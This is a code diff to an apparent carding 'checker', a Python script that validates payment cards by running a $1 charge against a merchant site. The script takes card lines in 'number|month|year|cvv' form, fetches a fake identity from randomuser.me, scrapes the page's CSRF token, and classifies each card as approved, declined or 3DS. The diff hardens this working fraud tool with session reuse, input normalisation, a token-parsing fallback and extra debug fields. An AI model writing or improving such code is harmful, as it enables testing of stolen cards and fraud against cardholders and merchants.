@@ -205,36 +205,46 @@ async def http_request(data, options):
     cookies = options.get('CustomCookies', {})
     timeout = options.get('TimeoutMilliseconds', 15000) / 1000
 
-    async with aiohttp.ClientSession() as session:
-        try:
-            if options['Method'] == 'GET':
-                async with session.get(
-                    options['Url'],
-                    headers=headers,
-                    cookies=cookies,
-                    timeout=timeout,
-                    allow_redirects=options.get('AutoRedirect', True),
-                    max_redirects=options.get('MaxNumberOfRedirects', 8)
-                ) as response:
-                    if options.get('ReadResponseContent', True):
-                        data['SOURCE'] = await response.text()
-                    return response
-            elif options['Method'] == 'POST':
-                async with session.post(
-                    options['Url'],
-                    headers=headers,
-                    cookies=cookies,
-                    data=options.get('Content', ''),
-                    timeout=timeout,
-                    allow_redirects=options.get('AutoRedirect', True),
-                    max_redirects=options.get('MaxNumberOfRedirects', 8)
-                ) as response:
-                    if options.get('ReadResponseContent', True):
-                        data['SOURCE'] = await response.text()
-                    return response
-        except Exception:
-            data['STATUS'] = 'ERROR'
-            return None
+    session = data.get('_session')
+    own_session = session is None
+    if own_session:
+        session = aiohttp.ClientSession()
+
+    try:
+        if options['Method'] == 'GET':
+            async with session.get(
+                options['Url'],
+                headers=headers,
+                cookies=cookies,
+                timeout=timeout,
+                allow_redirects=options.get('AutoRedirect', True),
+                max_redirects=options.get('MaxNumberOfRedirects', 8)
+            ) as response:
+                data['STATUS_CODE'] = response.status
+                if options.get('ReadResponseContent', True):
+                    data['SOURCE'] = await response.text()
+                return response
+        elif options['Method'] == 'POST':
+            async with session.post(
+                options['Url'],
+                headers=headers,
+                cookies=cookies,
+                data=options.get('Content', ''),
+                timeout=timeout,
+                allow_redirects=options.get('AutoRedirect', True),
+                max_redirects=options.get('MaxNumberOfRedirects', 8)
+            ) as response:
+                data['STATUS_CODE'] = response.status
+                if options.get('ReadResponseContent', True):
+                    data['SOURCE'] = await response.text()
+                return response
+    except Exception as e:
+        data['STATUS'] = 'ERROR'
+        data['ERROR'] = repr(e)
+        return None
+    finally:
+        if own_session:
+            await session.close()
 
 def parse_between_strings(data, source, start, end, case_sensitive=True, default="", regex_escape=False, use_regex=False):
     try:
@@ -283,23 +293,38 @@ def extract_message(source):
 def parse_card_input(card_input):
     try:
         card_number, month, year, cvv = card_input.strip().split('|')
+        card_number = re.sub(r'\s+', '', card_number)
+        month = month.strip().zfill(2)
+        year = year.strip()
+        if len(year) == 2:
+            year = '20' + year
+        cvv = cvv.strip().zfill(3)
+        if not (13 <= len(card_number) <= 19) or not (1 <= int(month) <= 12):
+            return None
         return {
             'cc': card_number,
             'month': month,
             'year': year,
             'cvv': cvv
         }
-    except ValueError:
+    except (ValueError, TypeError):
         return None
 
 async def process_card(data, card):
+    data['_session'] = aiohttp.ClientSession()
+    try:
+        return await _process_card(data, card)
+    finally:
+        await data['_session'].close()
+
+async def _process_card(data, card):
     data['input'] = card
     data['ExecutingBlock'] = "Http Request"
     await http_request(data, {
         'Content': '',
         'ContentType': 'application/x-www-form-urlencoded',
         'UrlEncodeContent': False,
-        'Url': 'https://randomuser.me/api/',
+        'Url': 'https://randomuser.me/api/?nat=us',
         'Method': 'GET',
         'AutoRedirect': True,
         'MaxNumberOfRedirects': 8,
@@ -368,7 +393,6 @@ async def process_card(data, card):
             'Accept-Encoding': 'gzip, deflate, br',
             'Referer': 'https://www.google.com/',
             'Connection': 'keep-alive',
-            'Cookie': 'countrypreference=US',
             'Upgrade-Insecure-Requests': '1',
             'Sec-Fetch-Dest': 'document',
             'Sec-Fetch-Mode': 'navigate',
@@ -387,6 +411,9 @@ async def process_card(data, card):
 
     data['ExecutingBlock'] = "Parse"
     csrf = parse_between_strings(data, data.get('SOURCE', ''), '<meta name="csrf-token" content="', '" />', True, "", "", False)
+    if not csrf:
+        m2 = re.search(r'name="csrf-token"\s+content="([^"]+)"', data.get('SOURCE', ''))
+        csrf = m2.group(1) if m2 else ''
     data['csrf'] = csrf
 
     data['ExecutingBlock'] = "Http Request"
@@ -465,6 +492,8 @@ async def process_card(data, card):
             'card': f"{card['cc']}|{card['month']}|{card['year']}|{card['cvv']}",
             'status': 'FAIL',
             'message': msg or 'PaymentMethod creation failed',
+            'http_status': data.get('STATUS_CODE', 0),
+            'csrf_len': len(data.get('csrf', '')),
             'response': source[:500]
         }
 
@@ -557,6 +586,8 @@ async def process_card(data, card):
     data['ExecutingBlock'] = "Parse"
     source = data.get('SOURCE', '')
     source_lower = source.lower()
+    http_status = data.get('STATUS_CODE', 0)
+    csrf_len = len(data.get('csrf', ''))
 
     if 'redirecturl' in source_lower and '/thank-you' in source_lower:
         data['STATUS'] = 'SUCCESS'
@@ -564,6 +595,8 @@ async def process_card(data, card):
             'card': f"{card['cc']}|{card['month']}|{card['year']}|{card['cvv']}",
             'status': 'SUCCESS',
             'message': 'Approved - $1 charged successfully',
+            'http_status': http_status,
+            'csrf_len': csrf_len,
             'response': source[:500]
         }
 
@@ -578,6 +611,8 @@ async def process_card(data, card):
             'card': f"{card['cc']}|{card['month']}|{card['year']}|{card['cvv']}",
             'status': 'FAIL',
             'message': message or 'Card Declined',
+            'http_status': http_status,
+            'csrf_len': csrf_len,
             'response': source[:500]
         }
 
@@ -587,6 +622,8 @@ async def process_card(data, card):
             'card': f"{card['cc']}|{card['month']}|{card['year']}|{card['cvv']}",
             'status': '3DS',
             'message': message or 'Requires 3DS authentication',
+            'http_status': http_status,
+            'csrf_len': csrf_len,
             'response': source[:500]
         }
 
@@ -596,6 +633,8 @@ async def process_card(data, card):
             'card': f"{card['cc']}|{card['month']}|{card['year']}|{card['cvv']}",
             'status': 'SUCCESS',
             'message': message or 'Approved - $1 charged successfully',
+            'http_status': http_status,
+            'csrf_len': csrf_len,
             'response': source[:500]
         }
 
@@ -605,6 +644,8 @@ async def process_card(data, card):
             'card': f"{card['cc']}|{card['month']}|{card['year']}|{card['cvv']}",
             'status': 'FAIL',
             'message': message,
+            'http_status': http_status,
+            'csrf_len': csrf_len,
             'response': source[:500]
         }
 
@@ -613,6 +654,8 @@ async def process_card(data, card):
         'card': f"{card['cc']}|{card['month']}|{card['year']}|{card['cvv']}",
         'status': 'UNKNOWN',
         'message': f'Unknown Response: {source[:200]}',
+        'http_status': http_status,
+        'csrf_len': csrf_len,
         'response': source[:500]
     }
 
